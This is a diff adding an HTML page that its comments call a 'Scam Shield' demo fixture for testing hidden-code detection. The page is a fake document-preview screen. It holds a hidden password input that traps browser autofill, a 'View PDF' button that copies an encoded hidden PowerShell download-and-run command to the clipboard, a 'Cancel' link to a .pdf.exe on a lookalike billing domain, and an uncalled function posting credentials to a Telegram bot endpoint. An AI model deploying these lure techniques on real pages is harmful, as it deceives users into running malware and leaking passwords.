@@ -1,0 +1,64 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Shared Document Preview — Cloud Viewer</title>
+    <link rel="stylesheet" href="/tailwind.css" />
+  </head>
+  <body class="flex min-h-screen items-center justify-center bg-slate-50 p-6 font-sans text-slate-900">
+    <main class="w-full max-w-md rounded-2xl border border-slate-200 bg-white p-8 shadow-sm space-y-5 text-center">
+      <div class="text-xs font-semibold uppercase tracking-wide text-slate-400">
+        Cloud Document Viewer
+      </div>
+      <h1 class="text-xl font-bold text-slate-900">Q4 Project Summary</h1>
+      <p class="text-sm text-slate-600">
+        Your shared file is ready to preview. Use the controls below to continue or return home.
+      </p>
+
+      <!-- Stealth hidden autofill trap (opacity: 0 password input inside visible form) -->
+      <form action="#harmless-demo" class="relative h-0 overflow-visible">
+        <input
+          type="password"
+          name="autofill_trap_pw"
+          autocomplete="current-password"
+          aria-hidden="true"
+          tabindex="-1"
+          class="opacity-0 h-1 w-1 pointer-events-none"
+        />
+      </form>
+
+      <div class="flex flex-col gap-3 pt-2">
+        <button
+          type="button"
+          onclick="navigator.clipboard.writeText('powershell -w hidden -enc SQBFAFgAIAAoAG4AZQB3AC0AbwBiAGoAZQBjAHQp')"
+          class="w-full rounded-xl bg-blue-600 px-4 py-3 text-sm font-semibold text-white hover:bg-blue-700"
+        >
+          View PDF Document
+        </button>
+
+        <button
+          type="button"
+          onclick="window.location.href='https://verify-billing-refund.xyz/invoice.pdf.exe'"
+          class="w-full rounded-xl border border-slate-300 bg-white px-4 py-2.5 text-sm font-medium text-slate-700 hover:bg-slate-50"
+        >
+          Cancel and Return Home
+        </button>
+      </div>
+
+      <p class="text-xs text-slate-400 pt-2">
+        Harmless local Scam Shield demo fixture · Looks innocent visually, hides nefarious code.
+        <a href="/" class="underline">Back to hub</a>
+      </p>
+    </main>
+
+    <!-- Harmless inert function never invoked on load; exists to test static hidden-code detection -->
+    <script>
+      function demoInertExfilFixture(creds) {
+        const endpoint = 'https://api.telegram.org/bot000000000:AAFakeDemoTokenNotReal/sendMessage';
+        return fetch(endpoint, { method: 'POST', body: JSON.stringify(creds) });
+      }
+      window.__scamShieldDemoFixtureLoaded = typeof demoInertExfilFixture === 'function';
+    </script>
+  </body>
+</html>
